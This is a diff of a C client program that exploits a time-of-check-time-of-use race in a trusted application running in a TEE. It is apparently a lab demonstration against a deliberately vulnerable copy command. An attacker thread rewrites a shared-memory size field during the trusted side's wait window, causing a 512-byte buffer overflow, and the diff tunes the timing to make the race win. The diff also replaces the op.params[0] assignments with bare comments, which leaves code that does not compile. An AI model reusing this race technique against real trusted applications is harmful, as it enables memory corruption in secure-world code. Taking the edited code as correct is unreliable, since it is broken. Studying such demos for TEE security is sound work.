@@ -16,14 +16,27 @@ typedef struct {
 	volatile int running;
 } race_context_t;
 
-// Thread that continuously modifies the shared memory
+// Thread that modifies shared memory during the race window
 void *race_thread(void *arg)
 {
 	race_context_t *ctx = (race_context_t *)arg;
 
-	while (ctx->running) {
-		*ctx->size_ptr = ATTACK_SIZE;  // Change size to overflow value!
-		usleep(100);  // Small delay
+	while (ctx->running) {//ensure that first configuration is set
+		// Wait for a new attempt to start (value becomes SAFE_SIZE)
+		while (ctx->running && *ctx->size_ptr != SAFE_SIZE) {
+			usleep(10);  // Check every 10us
+		}
+
+		if (!ctx->running) break;
+
+		// Give TA time to read the initial value (64) and start validation
+		usleep(500);  // Wait 500μs before attacking
+
+		// Now change it during the TEE_Wait() window in the TA
+		if (ctx->running && *ctx->size_ptr == SAFE_SIZE) {
+			*ctx->size_ptr = ATTACK_SIZE;  //This will correspond to the attack
+			usleep(1000);  // Keep it at 512 for 1ms to ensure it is used
+		}
 	}
 
 	return NULL;
@@ -32,19 +45,24 @@ void *race_thread(void *arg)
 void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 {
 	TEEC_Result res;
-	TEEC_Operation op;
+	TEEC_Operation op;//package sent to the TA
 	TEEC_SharedMemory shm_size, shm_data, shm_output;
+	
+	//memory region that both Normal World and Secure World can access
+	//Normal World allocates it
+    //Secure World receives a pointer to it
+
 	uint32_t err_origin;
 	pthread_t attacker_thread;
 	race_context_t race_ctx;
 
 	printf("\n=== RACE CONDITION ATTACK ===\n\n");
-	printf("This demonstrates a Time-of-Check-Time-of-Use (TOCTOU) vulnerability\n");
-	printf("where shared memory is modified between validation and use.\n\n");
+	printf("This demonstrates a shared memopry race condition vulnerability\n");
+	printf("shared memory is modified between validation and use.\n\n");
 
 	// Allocate shared memory for size parameter
-	shm_size.size = sizeof(uint32_t);
-	shm_size.flags = TEEC_MEM_INPUT | TEEC_MEM_OUTPUT;
+	shm_size.size = sizeof(uint32_t); // 4 bytes
+	shm_size.flags = TEEC_MEM_INPUT | TEEC_MEM_OUTPUT; //Both directions
 	shm_size.buffer = NULL;
 
 	res = TEEC_AllocateSharedMemory(ctx, &shm_size);
@@ -54,8 +72,8 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 	}
 
 	// Allocate shared memory for data
-	shm_data.size = ATTACK_SIZE;
-	shm_data.flags = TEEC_MEM_INPUT;
+	shm_data.size = ATTACK_SIZE; // 512 bytes
+	shm_data.flags = TEEC_MEM_INPUT;//send data from CA to TA
 	shm_data.buffer = NULL;
 
 	res = TEEC_AllocateSharedMemory(ctx, &shm_data);
@@ -66,8 +84,8 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 	}
 
 	// Allocate shared memory for output
-	shm_output.size = ATTACK_SIZE;
-	shm_output.flags = TEEC_MEM_OUTPUT;
+	shm_output.size = ATTACK_SIZE; // 512 bytes
+	shm_output.flags = TEEC_MEM_OUTPUT;//receive data from TA to CA
 	shm_output.buffer = NULL;
 
 	res = TEEC_AllocateSharedMemory(ctx, &shm_output);
@@ -89,10 +107,10 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 	// Start the attacker thread
 	pthread_create(&attacker_thread, NULL, race_thread, &race_ctx);
 
-	printf("Starting attack... Racing to modify size from %d to %d\n",
+	printf("Starting attack: Racing to modify size from %d to %d\n",
 		SAFE_SIZE, ATTACK_SIZE);
 	printf("Expected behavior: TA should only copy %d bytes\n", SAFE_SIZE);
-	printf("Exploited behavior: TA copies %d bytes (buffer overflow!)\n\n", ATTACK_SIZE);
+	printf("Exploited behavior: TA copies %d bytes (buffer overflow)\n\n", ATTACK_SIZE);
 
 	// Invoke the vulnerable command multiple times
 	int successful_exploits = 0;
@@ -100,22 +118,24 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 		// Reset to safe size before each attempt
 		*race_ctx.size_ptr = SAFE_SIZE;
 
-		// Small delay to let the race thread start
-		usleep(50);
+		// Invoke immediately to let TA read initial value
+		// The race thread will change it during TEE_Wait()
 
 		// Prepare operation
-		memset(&op, 0, sizeof(op));
+		memset(&op, 0, sizeof(op));//Clear any leftover data from previous use
 		op.paramTypes = TEEC_PARAM_TYPES(
 			TEEC_MEMREF_WHOLE,
 			TEEC_MEMREF_WHOLE,
 			TEEC_MEMREF_WHOLE,
 			TEEC_NONE
 		);
+		//Using TEEC_MEMREF_WHOLE inst of TEEC_MEMREF_TEMP_INPUT/ TEEC_MEMREF_TEMP_OUTPUT (Temporary buffers)
+		// to be able to race the condition on shared memory
 
 		// Set parameters using the shared memory
-		op.params[0].memref.parent = &shm_size;
-		op.params[0].memref.offset = 0;
-		op.params[0].memref.size = shm_size.size;
+		op.params[0].memref.parent // Which shared memory to use
+		op.params[0].memref.offset // Start position in that memory
+		op.params[0].memref.size // How many bytes to use
 
 		op.params[1].memref.parent = &shm_data;
 		op.params[1].memref.offset = 0;
@@ -125,7 +145,7 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 		op.params[2].memref.offset = 0;
 		op.params[2].memref.size = shm_output.size;
 
-		// Invoke - the race thread will try to change size!
+		// Invoke, the race thread will try to change size
 		res = TEEC_InvokeCommand(sess, TA_ATTACK_CMD_VULNERABLE_COPY,
 			&op, &err_origin);
 
@@ -137,7 +157,7 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 				i+1, final_size, copied);
 
 			if (copied > SAFE_SIZE) {
-				printf(" [EXPLOIT SUCCESSFUL!]");
+				printf(" [EXPLOIT SUCCESSFUL]");
 				successful_exploits++;
 			}
 			printf("\n");
@@ -156,7 +176,7 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 	printf("Success rate: %d%%\n", successful_exploits * 10);
 
 	if (successful_exploits > 0) {
-		printf("\nVulnerability confirmed! The TA read shared memory multiple times,\n");
+		printf("\nVulnerability confirmed: The TA read shared memory multiple times,\n");
 		printf("allowing us to change the size between validation and use.\n");
 	} else {
 		printf("\nNo exploits succeeded. Try increasing TEE_Wait() in the TA.\n");
@@ -167,5 +187,5 @@ void run_race_condition_attack(TEEC_Context *ctx, TEEC_Session *sess)
 	TEEC_ReleaseSharedMemory(&shm_data);
 	TEEC_ReleaseSharedMemory(&shm_output);
 
-	printf("\nAttack complete!\n");
+	printf("\nAttack complete\n");
 }
